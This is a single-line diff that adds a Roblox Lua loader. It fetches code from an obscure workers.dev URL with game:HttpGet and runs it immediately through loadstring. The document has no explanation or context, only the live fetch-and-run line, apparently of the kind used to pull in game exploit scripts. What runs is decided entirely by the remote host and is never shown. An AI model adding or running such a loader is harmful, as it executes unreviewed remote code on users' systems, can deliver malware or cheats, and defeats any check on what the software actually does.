@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://vloxdworker.unun004113g.workers.dev/loader"))()
